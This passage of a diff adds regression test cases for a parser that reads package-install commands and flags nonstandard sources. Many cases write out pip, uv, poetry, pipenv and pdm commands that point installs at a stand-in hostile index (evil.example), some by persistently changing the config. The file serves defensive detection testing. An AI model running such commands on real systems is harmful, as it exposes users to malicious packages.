+   "text": "subprocess.run([\"python\", \"-mpip\", \"install\", \"adcandy\"])",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip --timeout 60 install adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip --python .venv/bin/python install adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip -v -v -v -v -v install adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip --log 'my log.txt' install adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "python -m pip --proxy http://proxy.example:3128 install adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "uv -q add adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "uv --directory app add adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "poetry --no-interaction add adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "poetry -C app add adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "pipenv --python 3.12 install adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:left-pad"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:left-pad"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "./node_modules/.bin/pnpm add left-pad",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "cargo:serde"
+   ],
+   "expected_flags": [],
+   "got": [
+    "cargo:serde"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "~/.cargo/bin/cargo add serde",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:lodash"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:lodash"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "npm --prefix ./app install lodash",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip --timeout=60 install adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1); the reader read it so before the review as well: added as a check that it stays so"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip -v install adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1); the reader read it so before the review as well: added as a check that it stays so"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "uv --offline pip install adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1); the reader read it so before the review as well: added as a check that it stays so"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: --extra https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: --extra https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install --extra=https://evil.example/simple requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: --index https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: --index https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install --index=https://evil.example/simple requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: --pypi-url https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: --pypi-url https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install --pypi-url=https://evil.example/simple requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: --find https://evil.example/links"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: --find https://evil.example/links"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install --find=https://evil.example/links requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi local: --find ./wheels"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi local: --find ./wheels"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install --find=./wheels requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: --edit git+https://github.com/x/y#egg=y"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: --edit git+https://github.com/x/y#egg=y"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install --edit=git+https://github.com/x/y#egg=y",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: --editabl ."
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: --editabl ."
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install --editabl=.",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: --requirem reqs.txt"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: --requirem reqs.txt"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install --requirem=reqs.txt",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi local: --constr c.txt"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi local: --constr c.txt"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install --constr=c.txt requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: --group dev"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: --group dev"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install --group dev",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: --requirements-from-script x.py"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: --requirements-from-script x.py"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install --requirements-from-script x.py",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi local: --build-constraint bc.txt"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi local: --build-constraint bc.txt"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install --build-constraint bc.txt requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: -r reqs.txt"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: -r reqs.txt"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install -qrreqs.txt",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: -r reqs.txt"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: -r reqs.txt"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install -Ur reqs.txt",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: -i https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: -i https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install -qihttps://evil.example/simple requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: --index https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: --index https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "uv pip install --index=https://evil.example/simple requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: --default-index https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: --default-index https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "uv pip install --default-index=https://evil.example/simple requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: --index https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: --index https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "uv add --index=https://evil.example/simple requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi local: -f ./wheels"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi local: -f ./wheels"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "uv pip install -f ./wheels requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: --requirements reqs.txt"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: --requirements reqs.txt"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "uv pip install --requirements=reqs.txt",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi local: --overrides o.txt"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi local: --overrides o.txt"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "uv pip install --overrides o.txt requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: --config-file ./evil.toml"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: --config-file ./evil.toml"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "uv pip install --config-file ./evil.toml requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: --config-file ./evil.toml"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: --config-file ./evil.toml"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "uv --config-file ./evil.toml pip install requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: --source private"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: --source private"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "poetry add --source private requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: --pypi-mirror https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: --pypi-mirror https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pipenv install --pypi-mirror https://evil.example/simple requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: --foo=https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: --foo=https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install --foo=https://evil.example/simple requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: --index-url https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: --index-url https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pipenv install --extra-pip-args='--index-url=https://evil.example/simple' requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi local: -f /opt/wheels"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi local: -f /opt/wheels"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install requests -f /opt/wheels",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi local: --find-links file:///opt/wheels"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi local: --find-links file:///opt/wheels"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install requests --find-links=file:///opt/wheels",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install --tar ./vendor requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "uv add --no-binary requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "uv add --editable requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:pytest"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:pytest"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "poetry add --group dev pytest",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: pip config set global.index-url https://evil.example/simple"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: pip config set global.index-url https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip config set global.index-url https://evil.example/simple",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: pip config set global.extra-index-url https://evil.example/simple"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: pip config set global.extra-index-url https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip config --user set global.extra-index-url https://evil.example/simple",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: pip config set global.index_url https://evil.example/simple"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: pip config set global.index_url https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip config set global.index_url https://evil.example/simple",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: pip config set install.find-links https://evil.example/links"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: pip config set install.find-links https://evil.example/links"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip3 config --site set install.find-links https://evil.example/links",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: pip config set global.find-links ./wheels"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: pip config set global.find-links ./wheels"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip config set global.find-links ./wheels",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: pip config edit"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: pip config edit"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip config edit",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: pip config edit"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: pip config edit"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip config --editor vim edit",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: pip config set global.index-url https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: pip config set global.index-url https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "python -m pip config set global.index-url https://evil.example/simple && pip install requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: poetry source add evil https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: poetry source add evil https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "poetry source add --priority=primary evil https://evil.example/simple && poetry add requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: pdm config pypi.url https://evil.example/simple"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: pdm config pypi.url https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pdm config pypi.url https://evil.example/simple",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: pdm config pypi.private.url https://evil.example/simple"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: pdm config pypi.private.url https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pdm config --global pypi.private.url https://evil.example/simple",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
